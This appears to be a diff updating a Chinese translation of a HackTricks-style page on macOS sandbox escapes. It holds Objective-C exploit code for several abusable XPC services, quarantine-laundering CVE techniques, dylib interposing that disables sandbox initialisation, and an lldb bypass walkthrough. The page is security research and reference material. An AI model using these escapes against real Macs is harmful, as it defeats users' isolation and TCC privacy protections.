@@ -1,78 +1,81 @@
-# macOS Sandbox Debug & Bypass
+# <span class="translation-source-anchor" id="macos-sandbox-debug--bypass"></span>macOS 沙盒调试与绕过
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## Sandbox 加载过程
+## <span class="translation-source-anchor" id="sandbox-loading-process"></span>沙盒加载过程
 
 <figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>图片来源：<a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
 
-在上图中，可以看到运行带有 entitlement **`com.apple.security.app-sandbox`** 的应用程序时，**sandbox 的加载过程**。
+从上一张图片中可以看到，当运行具有权限 **`com.apple.security.app-sandbox`** 的应用时，**沙盒将如何加载**。
 
-编译器会将 `/usr/lib/libSystem.B.dylib` 链接到二进制文件。
+编译器会将 `/usr/lib/libSystem.B.dylib` 链接到二进制文件中。
 
-接着，**`libSystem.B`** 会调用多个函数，直到 **`xpc_pipe_routine`** 将应用程序的 entitlements 发送给 **`securityd`**。Securityd 会检查该进程是否应被隔离在 sandbox 中；如果是，就会将其隔离。\
-最后，通过调用 **`__sandbox_ms`** 激活 sandbox，而它会调用 **`__mac_syscall`**。<sup>[[1]](#references)[[3]](#references)</sup>
+接着，**`libSystem.B`** 会调用多个函数，直到 **`xpc_pipe_routine`** 将应用的权限发送给 **`securityd`**。Securityd 会检查该进程是否应被隔离在沙盒中；如果是，就会将其隔离。\
+最后，调用 **`__sandbox_ms`** 激活沙盒，而它会调用 **`__mac_syscall`**。<sup>[[1]](#references)[[3]](#references)</sup>
 
-## 可能的 Bypass 方法
+## <span class="translation-source-anchor" id="possible-bypasses"></span>可能的绕过方法
 
-### Bypass quarantine attribute
+### <span class="translation-source-anchor" id="bypassing-quarantine-attribute"></span>绕过隔离属性
 
-**由 sandboxed 进程创建的文件**会被附加 **quarantine attribute**，以防止 sandbox escape：如果你放入一个新应用并尝试启动它，quarantine flag 会阻止它。因此，**如果你能放入一个不带 quarantine attribute 的文件或文件夹，就能逃出 App Sandbox**——只要放入一个 `.app` bundle，再用 `open` 启动它即可，因为新启动的进程由 LaunchServices 运行，而不在你的 sandbox 中。
+**由沙盒进程创建的文件**会被附加**隔离属性**，以防止逃逸沙盒：如果你放入一个新应用并尝试启动它，隔离标记就会阻止它运行。因此，**如果你能放入一个*不带*隔离属性的文件或文件夹，就能逃出 App Sandbox**——只需放入一个 `.app` 捆绑包并用 `open` 启动它，因为新启动的进程是在 LaunchServices 下运行，而不是在你的沙盒中运行。
 
-要可靠地创建一个**不带 quarantine 的文件**，可以让**另一个进程替你创建文件**。正如 Mickey Jin 在 [**A New Era of macOS Sandbox Escapes**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) 中所述，**App Sandbox** 会给放入的文件添加 quarantine，但在 Service Sandbox 中运行的 **XPC services 不会**。因此，多个无需身份验证的 XPC services 可被用作“quarantine laundering”原语：<sup>[[4]](#references)</sup>
+获得**未隔离的文件**的可靠方法，是让**另一个进程替你创建文件**。正如 Mickey Jin 在[**macOS 沙盒逃逸的新时代**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)中所述，**App Sandbox** 会为放入的文件添加隔离标记，但**在 Service Sandbox 下运行的 XPC 服务不会这样做**。因此，若干未经身份验证的 XPC 服务可被用作“隔离洗白”手段：<sup>[[4]](#references)</sup>
 
-- **CVE-2023-27944** (`TrialArchivingService`) 和 **CVE-2023-32414** (`ArchiveService`)：将 sandboxed app 传入的 archive 解压到指定位置，**且不会将 quarantine xattr 传播到解压后的内容**。
-- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`)：`submitSignpostDataWithConfig:` 中的路径遍历漏洞可创建**任意不带 quarantine 的目录**，足以在容器外构建完整的 `.app` bundle 结构。
-- **CVE-2024-27864** (`diskimagescontroller.xpc`)：挂载带 quarantine 的 DMG，**但不会给生成的设备添加 quarantine**，因此可以启动挂载卷上的应用。
+- **CVE-2023-27944**（`TrialArchivingService`）和 **CVE-2023-32414**（`ArchiveService`）：将沙盒应用传入的归档解压到指定位置，**且不会将隔离扩展属性传播到解压出的内容**。
+- **CVE-2023-42977**（`PerfPowerServicesSignpostReader`）：`submitSignpostDataWithConfig:` 中的路径遍历漏洞允许**创建任意目录且不带隔离属性**，足以在容器外构建完整的 `.app` 捆绑包结构。
+- **CVE-2024-27864**（`diskimagescontroller.xpc`）：挂载已隔离的 DMG，**但不会隔离由此生成的设备**，因此挂载卷上的应用可以启动。
 
 > [!TIP]
-> 解压操作通常会**丢弃可执行权限位**。CVE-2023-27944 使用的 workaround 是，将指向现有已签名系统二进制文件（例如 `/System/Library/CoreServices/Automator Application Stub`）的**符号链接**设为 bundle 的主可执行文件，这样无需给放入的文件添加 `+x` 权限也能启动。
+> 解压操作通常会**移除可执行权限位**。CVE-2023-27944 中采用的变通方法，是将指向现有已签名系统二进制文件（例如 `/System/Library/CoreServices/Automator Application Stub`）的**符号链接**设为捆绑包的主可执行文件；这样无需为放入的文件设置 `+x`，它仍然可以启动。
 
 > [!CAUTION]
-> 这之所以有效，是因为检查依据是**被启动项目上的 flag**：*"When an app or other executable code is run from the Finder or GUI, macOS checks its quarantine flag before loading it"*，之后才会 *"it's handed over to Gatekeeper for full 'first run' security checks"*（[Explainer: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)）。你启动的 bundle 上没有 flag，就不会经过 Gatekeeper 检查——这正是上述 CVE 提供的原语。<sup>[[5]](#references)</sup>
+> 之所以有效，是因为检查依据的是**即将启动的项目上的标记**：*“从 Finder 或图形界面运行应用或其他可执行代码时，macOS 会在加载前检查其隔离标记”*， 之后才会 *“将其交给 Gatekeeper，进行完整的‘首次运行’安全检查”*（[隔离机制说明](https://eclecticlight.co/2021/12/11/explainer-quarantine/)）。你启动的捆绑包上没有标记，就不会经过 Gatekeeper 检查——这正是上述 CVE 提供的手段。<sup>[[5]](#references)</sup>
 >
-> 请注意，如果某个 `.app` bundle 已获准运行（它带有一个设置了“authorized to run” flag 的 quarantine xattr），你也可以滥用它……但现在你无法写入 **`.app`** bundle，除非拥有某些特权 TCC 权限（而在 sandbox 中你不会有这些权限）。
+> 请注意，如果某个 `.app` 捆绑包已获准运行（它带有值为“已获准运行”的隔离扩展属性标记），你也可以滥用它……不过，此时你无法写入 **`.app`** 捆绑包内部，除非你拥有某些特权 TCC 权限（而你在沙盒中不会有这些权限）。
 
-### 滥用 Open 功能
+### <span class="translation-source-anchor" id="abusing-open-functionality"></span>滥用 Open 功能
 
-在[**Word sandbox bypass 的最后几个示例**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv)中，可以看到如何滥用 **`open`** CLI 功能来 bypass sandbox。
+在[**最近几个 Word 沙盒绕过示例**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv)中，可以看到如何滥用 **`open`** CLI 功能来绕过沙盒。
+
 
 {{#ref}}
 macos-office-sandbox-bypasses.md
 {{#endref}}
 
-### Launch Agents/Daemons
+### <span class="translation-source-anchor" id="launch-agentsdaemons"></span>启动代理/守护进程
 
-即使某个应用程序**本应处于 sandbox 中**（`com.apple.security.app-sandbox`），如果它是**从 LaunchAgent**（例如 `~/Library/LaunchAgents`）启动的，也可以 bypass sandbox。\
-如[**这篇文章**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)所述，如果你想通过 sandboxed 应用获得 persistence，可以让它作为 LaunchAgent 自动运行，并尝试通过 DyLib 环境变量注入恶意代码。<sup>[[6]](#references)</sup>
+即使某个应用程序**本应处于沙盒中**（`com.apple.security.app-sandbox`），例如，只要它是**从启动代理执行的**（`~/Library/LaunchAgents`），就有可能绕过沙盒。\
+如[**这篇文章**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)所述， 如果你想让沙盒化应用程序实现持久化，可以将其设置为由启动代理自动执行，还可以通过 DyLib 环境变量注入恶意代码。<sup>[[6]](#references)</sup>
 
-### 滥用 Auto Start Locations
+### <span class="translation-source-anchor" id="abusing-auto-start-locations"></span>滥用自动启动位置
 
-如果 sandboxed 进程可以在某个位置**写入**，而稍后有一个**非 sandboxed 应用会在该位置运行二进制文件**，那么它只需**将二进制文件放在那里**就能逃出 sandbox。`~/Library/LaunchAgents` 或 `/System/Library/LaunchDaemons` 是此类位置的典型示例。
+如果沙盒进程能够在某个位置**写入**，而**之后有未沙盒化的应用程序会在该位置运行二进制文件**，那么只需将二进制文件放在那里，便**能够逃逸**。这类位置的典型例子包括 `~/Library/LaunchAgents` 或 `/System/Library/LaunchDaemons`。
 
-你甚至可能需要**两个步骤**：先让一个具有**更宽松 sandbox**（`file-read*`、`file-write*`）的进程执行你的代码，再由该代码写入一个之后会在**非 sandbox 环境中执行**的位置。
+为此，甚至可能需要**两个步骤**：先让具有**更宽松沙盒**（`file-read*`、`file-write*`）的进程执行你的代码，由该代码在某个位置写入内容，之后该内容将在那里**以未沙盒化方式执行**。
 
-查看此页面了解 **Auto Start locations**：
+查看此页面，了解**自动启动位置**：
+
 
 {{#ref}}
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-### 滥用其他进程
+### <span class="translation-source-anchor" id="abusing-other-processes"></span>滥用其他进程
 
-如果你能从该 sandboxed 进程**攻陷其他进程**，而那些进程运行在限制较少的 sandbox（或完全没有 sandbox）中，就能逃到它们的 sandbox 中：
+如果你能够从沙盒进程中**攻陷其他进程**，而这些进程运行在限制较少（或没有限制）的沙盒中，就能够逃逸到它们的沙盒中：
+
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-### 可用的系统和用户 Mach services
+### <span class="translation-source-anchor" id="available-system-and-user-mach-services"></span>可用的系统和用户 Mach 服务
 
-Sandbox 还允许通过 `application.sb` profile 中定义的 XPC 与特定 **Mach services** 通信。如果你能**滥用**其中一项 service，就可能**逃出 sandbox**。
+沙盒还允许通过 XPC 与某些**Mach 服务**通信，这些服务定义在配置文件 `application.sb` 中。如果你能够**滥用**其中某项服务，就可能**逃逸沙盒**。
 
-如[这篇 writeup](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)所述，Mach services 的信息存储在 `/System/Library/xpc/launchd.plist` 中。搜索该文件中的 `<string>System</string>` 和 `<string>User</string>`，即可找到所有 System 和 User Mach services。<sup>[[4]](#references)</sup>
+如[这篇分析](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)所述，Mach 服务的信息存储在 `/System/Library/xpc/launchd.plist` 中。在该文件中搜索 `<string>System</string>` 和 `<string>User</string>`，即可找到所有系统和用户 Mach 服务。<sup>[[4]](#references)</sup>
 
-此外，还可以调用 `bootstrap_look_up` 来检查 sandboxed 应用是否能访问某个 Mach service：
+此外，还可以通过调用 `bootstrap_look_up`，检查沙盒化应用程序是否可以使用某个 Mach 服务：
 
 ```objectivec
 void checkService(const char *serviceName) {
@@ -97,32 +100,32 @@ void print_available_xpc(void) {
 }
 ```
 
-### 可用的 PID Mach services
+### <span class="translation-source-anchor" id="available-pid-mach-services"></span>可用的 PID Mach 服务
 
-这些 Mach services 最早在[这篇文章](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)中被用于逃逸 sandbox。<sup>[[4]](#references)</sup> 当时，应用及其 framework **所需的所有 XPC services** 都能在应用的 PID domain 中看到（这些 Mach Services 的 `ServiceType` 为 `Application`）。
+这些 Mach 服务最初是在[这篇分析中被滥用来逃逸沙盒](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)的。当时，应用程序及其框架所需的**所有 XPC 服务**都可以在应用的 PID 域中看到（这些 Mach 服务的 `ServiceType` 为 `Application`）。<sup>[[4]](#references)</sup>
 
-要**联系 PID Domain XPC service**，只需在应用中通过类似下面的一行代码注册它：
+若要**联系 PID 域 XPC 服务**，只需在应用中通过类似下面的一行代码注册该服务：
 
 ```objectivec
 [[NSBundle bundleWithPath:@“/System/Library/PrivateFrameworks/ShoveService.framework"]load];
 ```
 
-此外，可以在 `System/Library/xpc/launchd.plist` 中搜索 `<string>Application</string>`，以找到所有 **Application** Mach services。
+此外，在 `System/Library/xpc/launchd.plist` 中搜索 `<string>Application</string>`，即可找到所有 **Application** Mach 服务。
 
-另一种查找有效 xpc services 的方法是检查以下目录中的服务：
+另一种查找有效 XPC 服务的方法是检查以下位置中的服务：
 
 ```bash
 find /System/Library/Frameworks -name "*.xpc"
 find /System/Library/PrivateFrameworks -name "*.xpc"
 ```
 
-Several examples abusing this technique can be found in the [**original writeup**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)，不过下面是一些总结示例。<sup>[[4]](#references)</sup>
+原始[**分析文章**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)中列举了多个滥用此技术的示例，以下是其中一些示例的摘要。<sup>[[4]](#references)</sup>
 
 #### /System/Library/PrivateFrameworks/StorageKit.framework/XPCServices/storagekitfsrunner.xpc
 
-该服务通过始终返回 `YES` 来允许所有 XPC 连接，而 `runTask:arguments:withReply:` 方法会使用任意参数执行任意命令。
+此服务通过始终返回 `YES` 来允许每个 XPC 连接，而方法 `runTask:arguments:withReply:` 会使用任意参数执行任意命令。
 
-这个 exploit“简单到只需”：
+该漏洞利用“简单到只需”：
 
 ```objectivec
 @protocol SKRemoteTaskRunnerProtocol
@@ -145,11 +148,11 @@ void exploit_storagekitfsrunner(void) {
 
 #### /System/Library/PrivateFrameworks/AudioAnalyticsInternal.framework/XPCServices/AudioAnalyticsHelperService.xpc
 
-此 XPC 服务始终返回 `YES`，因此允许所有客户端调用；`createZipAtPath:hourThreshold:withReply:` 方法接受文件夹路径，并将其压缩为 ZIP 文件。
+此 XPC 服务始终返回 `YES`，从而允许所有客户端；而 `createZipAtPath:hourThreshold:withReply:` 方法会接受文件夹路径，并将其压缩为 ZIP 文件。
 
-因此，可以生成伪造的应用文件夹结构，将其压缩，再解压并执行，从而逃逸 sandbox，因为新文件不会带有 quarantine attribute。
+因此，可以生成一个伪造的应用文件夹结构，将其压缩，然后解压并执行，从而逃逸沙盒，因为新文件不会带有隔离属性。
 
-利用方式如下：
+该漏洞利用如下：
 
 ```objectivec
 @protocol AudioAnalyticsHelperServiceProtocol
@@ -190,9 +193,9 @@ void exploit_AudioAnalyticsHelperService(void) {
 
 #### /System/Library/PrivateFrameworks/WorkflowKit.framework/XPCServices/ShortcutsFileAccessHelper.xpc
 
-此 XPC 服务可通过 `extendAccessToURL:completion:` 方法，向 XPC 客户端授予对任意 URL 的读写权限，而该方法接受任何连接。由于此 XPC 服务拥有 FDA 权限，因此可以滥用这些权限，完全绕过 TCC。
+此 XPC 服务允许通过方法 `extendAccessToURL:completion:` 向 XPC 客户端授予对任意 URL 的读写权限，而该方法接受任何连接。由于此 XPC 服务拥有 FDA，因此可以滥用这些权限，彻底绕过 TCC。
 
-利用方法如下：
+该漏洞利用如下：
 
 ```objectivec
 @protocol WFFileAccessHelperProtocol
@@ -222,25 +225,25 @@ void expoit_ShortcutsFileAccessHelper(NSString *target) {
 }
 ```
 
-### 静态编译与动态链接
+### <span class="translation-source-anchor" id="static-compiling--dynamically-linking"></span>静态编译与动态链接
 
-[**这项研究**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) 发现了 2 种绕过 Sandbox 的方法。因为 Sandbox 是在加载 **libSystem** 库时从 userland 应用的。如果二进制文件能够避免加载该库，就永远不会受到 Sandbox 限制：<sup>[[2]](#references)</sup>
+[**这项研究**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)发现了两种绕过沙盒的方法。由于沙盒是在用户态中、加载 **libSystem** 库时施加的，如果二进制文件能避免加载该库，就永远不会受到沙盒限制：<sup>[[2]](#references)</sup>
 
-- 如果二进制文件是**完全静态编译**的，就可以避免加载该库。
+- 如果二进制文件是**完全静态编译的**，就可以避免加载该库。
 - 如果**二进制文件不需要加载任何库**（因为链接器也位于 libSystem 中），它就不需要加载 libSystem。
 
-### Shellcodes
+### <span class="translation-source-anchor" id="shellcodes"></span>Shellcode
 
-请注意，ARM64 上的 **shellcodes** 甚至也需要链接到 `libSystem.dylib` 中：
+请注意，ARM64 上的**即使是 shellcode**也需要链接到 `libSystem.dylib`：
 
 ```bash
 ld -o shell shell.o -macosx_version_min 13.0
 ld: dynamic executables or dylibs must link with libSystem.dylib for architecture arm64
 ```
 
-### 未继承的限制
+### <span class="translation-source-anchor" id="not-inherited-restrictions"></span>不会继承的限制
 
-如 **[这篇 writeup 的 bonus](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** 中所述，类似这样的 sandbox 限制：<sup>[[4]](#references)</sup>
+正如 **[本文的补充部分](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** 所解释的，类似这样的沙盒限制：<sup>[[4]](#references)</sup>
 
 ```
 (version 1)
@@ -248,7 +251,7 @@ ld: dynamic executables or dylibs must link with libSystem.dylib for architectur
 (deny file-write* (literal "/private/tmp/sbx"))
 ```
 
-例如，新进程执行以下操作即可 bypass：
+可以通过新进程执行例如以下内容来绕过：
 
 ```bash
 mkdir -p /tmp/poc.app/Contents/MacOS
@@ -257,13 +260,13 @@ chmod +x /tmp/poc.app/Contents/MacOS/poc
 open /tmp/poc.app
 ```
 
-不过，当然，这个新进程不会继承父进程的 entitlements 或权限。
+不过，当然，这个新进程不会继承父进程的权利或特权。
 
-### 使用 spawn attributes 替换继承的沙箱（较旧版本的 macOS）
+### <span class="translation-source-anchor" id="replacing-an-inherited-sandbox-with-spawn-attributes-older-macos"></span>使用生成属性替换继承的沙盒（较旧版 macOS）
 
-普通的 `posix_spawn()` 子进程会继承父进程的沙箱。在 2026 年 2 月修复之前的 macOS 版本中，处于沙箱中的父进程可以通过 `posix_spawnattr_setmacpolicyinfo_np()`，向 `Sandbox` MAC 策略传入一个**内置配置文件名称**。随后，子进程会获得该配置文件，而不是继承父进程的限制。内置的 `no-network` 配置文件仍允许访问用户的主目录，因此像 `/bin/bash` 这样的子进程可以操作 App Sandbox 父进程无法访问的文件。这与 [LaunchServices `open` 路径](#not-inherited-restrictions)不同，后者由独立服务启动进程。有关通用输入路径，请参见 [MACF 策略专用 spawn attributes](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input)。<sup>[[7]](#references)</sup>
+普通的 `posix_spawn()` 子进程会继承其父进程的沙盒。在 2026 年 2 月修复之前的 macOS 版本中，沙盒化的父进程可以改为通过 `posix_spawnattr_setmacpolicyinfo_np()` 向 `Sandbox` MAC 策略传入一个**内置配置文件名称**。随后，子进程会采用该配置文件，*而不是*继承父进程的限制。内置的 `no-network` 配置文件仍允许访问用户主目录，因此，像 `/bin/bash` 这样的子进程可以操作 App Sandbox 父进程无法访问的文件。这与 [LaunchServices `open` 路径](#not-inherited-restrictions)不同；在那种情况下，是由独立服务启动进程。有关通用输入路径，请参阅 [MACF 策略专用生成属性](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input)。<sup>[[7]](#references)</sup>
 
-要在**受影响且隔离的 macOS 主机**上测试这一边界，可在应用容器之外的主目录中创建一个无害的 canary 文件。先从已处于沙箱中的父进程使用普通 `posix_spawn()` 启动同一个子进程，再使用选择 `no-network` 的 Sandbox spawn-attribute blob 启动它；比较子进程能否读取该 canary。以下代码片段使用了 Siguza 的[示例启动器](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)中私有的 `sandbox_spawnattr_t` 定义和函数声明。将其集成到测试应用时，请添加常规的错误处理。<sup>[[7]](#references)[[8]](#references)</sup>
+要在一台**受影响且隔离的 macOS 主机**上测试这一边界，请在主目录中、应用容器之外创建一个无害的诱饵文件。先从一个已处于沙盒中的父进程启动同一个子进程：先使用常规的 `posix_spawn()`，再使用选择 `no-network` 的沙盒启动属性数据块；比较子进程能否读取诱饵文件。以下代码片段使用 Siguza 的[示例启动器](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)中的私有 `sandbox_spawnattr_t` 定义和函数声明。将其集成到测试应用中时，请添加常规的错误处理。<sup>[[7]](#references)[[8]](#references)</sup>
 
 ```c
 sandbox_spawnattr_t sb;
@@ -278,11 +281,11 @@ int err = posix_spawn(&pid, "/bin/bash", NULL, &attr, argv, environ);
 if (!err) waitpid(pid, NULL, 0);
 ```
 
-成功返回 `posix_spawn()` 并不能证明已逃逸：应将**子进程的有效文件访问权限**与普通子进程基线进行比较。已打补丁的系统会拒绝已处于 sandbox 中的调用者请求内置配置文件，除非调用者拥有私有的 `com.apple.private.security.sandbox-spawnattrs` entitlement。不要将这种历史行为视为当前可用的绕过方式。<sup>[[7]](#references)</sup>
+`posix_spawn()`返回成功并不能证明发生了逃逸：请将**子进程的实际文件访问权限**与普通子进程的基线进行比较。已修补的系统会拒绝已处于沙盒中的调用方请求内置配置文件，除非其具有私有的 `com.apple.private.security.sandbox-spawnattrs` 权限。不要将这种历史行为视为当前仍然有效的绕过方式。<sup>[[7]](#references)</sup>
 
-### 权限声明
+### <span class="translation-source-anchor" id="entitlements"></span>权限
 
-请注意，即使应用拥有特定的 **entitlement**，某些**操作**也可能被 **sandbox 允许**，例如：
+请注意，即使某些**操作**在应用具有特定**权限**时，也可能**被沙盒允许**，例如：
 
 ```scheme
 (when (entitlement "com.apple.security.network.client")
@@ -294,16 +297,16 @@ if (!err) waitpid(pid, NULL, 0);
              [...]
 ```
 
-### Interposting Bypass
+### <span class="translation-source-anchor" id="interposting-bypass"></span>Interposting 绕过
 
-有关 **Interposting** 的更多信息，请查看：
+有关 **Interposting** 的更多信息，请参阅：
 
 
 {{#ref}}
 ../../../macos-proces-abuse/macos-function-hooking.md
 {{#endref}}
 
-#### Interpost `_libsecinit_initializer` 以阻止 sandbox
+#### <span class="translation-source-anchor" id="interpost-_libsecinit_initializer-to-prevent-the-sandbox"></span>Interpost `_libsecinit_initializer` 以阻止沙盒
 
 ```c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -329,7 +332,7 @@ _libsecinit_initializer called
 Sandbox Bypassed!
 ```
 
-#### Interpost `__mac_syscall` 以阻止沙盒
+#### <span class="translation-source-anchor" id="interpost-__mac_syscall-to-prevent-the-sandbox"></span>Interpost `__mac_syscall` 以阻止沙盒
 
 ```c:interpose.c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -375,9 +378,9 @@ __mac_syscall invoked. Policy: Sandbox, Call: 4
 Sandbox Bypassed!
 ```
 
-### 使用 lldb 调试并绕过 Sandbox
+### <span class="translation-source-anchor" id="debug--bypass-sandbox-with-lldb"></span>使用 lldb 调试并绕过沙盒
 
-让我们编译一个应该受到 Sandbox 限制的应用程序：
+我们来编译一个应该受到沙盒限制的应用：
 
 {{#tabs}}
 {{#tab name="sand.c"}}
@@ -420,7 +423,7 @@ int main() {
 {{#endtab}}
 {{#endtabs}}
 
-然后编译应用：
+然后编译该应用：
 
 ```bash
 # Compile it
@@ -433,14 +436,14 @@ codesign -s <cert-name> --entitlements entitlements.xml sand
 ```
 
 > [!CAUTION]
-> 应用会尝试**读取**文件 **`~/Desktop/del.txt`**，但 **Sandbox 不允许这样做**。\
-> 在那里创建一个文件，因为绕过 Sandbox 后，应用就能读取它：
+> 该应用将尝试**读取**文件 **`~/Desktop/del.txt`**，而**沙盒不允许这样做**。\
+> 在那里创建一个文件，因为绕过沙盒后，应用就能够读取它：
 >
 > ```bash
 > echo "Sandbox Bypassed" > ~/Desktop/del.txt
 > ```
 
-让我们调试应用程序，看看 Sandbox 何时加载：
+我们来调试该应用，看看沙盒何时加载：
 
 ```bash
 # Load app in debugging
@@ -519,17 +522,17 @@ Sandbox Bypassed!
 Process 2517 exited with status = 0 (0x00000000)
 ```
 
-> [!WARNING] > **即使绕过 Sandbox，TCC** 仍会询问用户是否允许该进程读取桌面中的文件
+> [!WARNING] > **即使绕过了沙盒，TCC** 仍会询问用户是否允许该进程读取桌面中的文件
 
 ## <span class="translation-source-anchor" id="references"></span>参考资料
 
-- [1] [Jonathan Levin - The Apple Sandbox: Deeper into the Quagmire (HITB GSEC 2016 slides)](http://newosxbook.com/files/HITSB.pdf)
-- [2] [Saagar Jha - Mac App Store Sandbox Escape](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
-- [3] [Jonathan Levin - The Apple Sandbox: Deeper into the Quagmire (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
-- [4] [Mickey Jin - A New Era of macOS Sandbox Escapes](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (unquarantined drops via XPC services: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
-- [5] [The Eclectic Light Company - Explainer: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
-- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): macOS TCC Bypass w/ Telegram using DyLib Injection (Part 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
-- [7] [Escaping the Apple Sandbox by Spawning an Executable](https://wts.dev/posts/sandbox-spawnattrs-escape/)
-- [8] [Siguza - sandbox-exec but for builtin profiles](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
+- [1] [Jonathan Levin - The Apple Sandbox：深入泥潭（HITB GSEC 2016 幻灯片）](http://newosxbook.com/files/HITSB.pdf)
+- [2] [Saagar Jha - Mac App Store 沙盒逃逸](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
+- [3] [Jonathan Levin - The Apple Sandbox：深入泥潭（HITB GSEC 2016）](https://www.youtube.com/watch?v=mG715HcDgO8)
+- [4] [Mickey Jin - macOS 沙盒逃逸新时代](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)（通过 XPC 服务投放未隔离文件：CVE-2023-27944、CVE-2023-32414、CVE-2023-42977、CVE-2024-27864）
+- [5] [Eclectic Light Company - 解读：隔离](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
+- [6] [Vicarius vSociety - CVE-2023-26818（沙盒）：通过 DyLib 注入使用 Telegram 绕过 macOS TCC（第 2 部分）](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
+- [7] [通过生成可执行文件逃逸 Apple 沙盒](https://wts.dev/posts/sandbox-spawnattrs-escape/)
+- [8] [Siguza - sandbox-exec，但适用于内置配置文件](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
